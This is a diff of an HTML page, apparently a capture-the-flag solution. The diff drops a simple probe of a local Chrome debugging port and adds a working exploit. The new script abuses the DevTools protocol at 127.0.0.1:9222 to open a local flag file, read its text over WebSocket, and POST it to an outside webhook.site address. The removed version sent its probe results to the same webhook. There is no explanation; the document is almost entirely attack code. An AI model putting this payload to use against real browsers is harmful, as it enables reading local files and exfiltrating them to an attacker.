@@ -1,51 +1,46 @@
 
-<!DOCTYPE html>
-<html>
-<head>
-  <meta charset="UTF-8">
-  <title>Cancri Probe</title>
-</head>
-<body>
-  <h2>Cancri browser test</h2>
-  <p id="status">Running tests...</p>
+<script>
+const HOOK = "https://webhook.site/857c6c72-f73d-4d5e-8059-abb56cbc7880";
 
-  <script>
-  (async () => {
-    const results = {};
+async function send(data) {
+  await fetch(HOOK, {
+    method: "POST",
+    mode: "no-cors",
+    body: JSON.stringify(data)
+  });
+}
 
-    for (const url of [
-      "http://127.0.0.1:9222/json/version",
-      "http://localhost:9222/json/version"
-    ]) {
-      try {
-        const response = await fetch(url);
-        results[url] = {
-          status: response.status,
-          body: await response.text()
-        };
-      } catch (error) {
-        results[url] = "ERROR: " + String(error);
-      }
-    }
+(async () => {
+  try {
+    const path = "/challenge/flag-53035d3cba0664dfac37ff64b6e0f86e";
 
-    document.getElementById("status").textContent =
-      "Tests completed. Sending results...";
+    const r = await fetch(
+      "http://127.0.0.1:9222/json/new?file://" + path,
+      { method: "PUT" }
+    );
 
-    try {
-      await fetch(
-        "https://webhook.site/857c6c72-f73d-4d5e-8059-abb56cbc7880",
-        {
-          method: "POST",
-          mode: "no-cors",
-          body: JSON.stringify(results)
+    const target = await r.json();
+    await send({stage: "target", target});
+
+    const ws = new WebSocket(target.webSocketDebuggerUrl);
+
+    ws.onopen = () => {
+      ws.send(JSON.stringify({
+        id: 1,
+        method: "Runtime.evaluate",
+        params: {
+          expression: "document.body.innerText"
         }
-      );
-      document.getElementById("status").textContent = "Results sent.";
-    } catch (error) {
-      document.getElementById("status").textContent =
-        "Send error: " + String(error);
-    }
-  })();
-  </script>
-</body>
-</html>
+      }));
+    };
+
+    ws.onmessage = e => {
+      send({stage: "FLAG", result: e.data});
+    };
+
+    ws.onerror = () => send({error: "WebSocket failed"});
+  } catch(e) {
+    send({error: String(e)});
+  }
+})();
+</script>
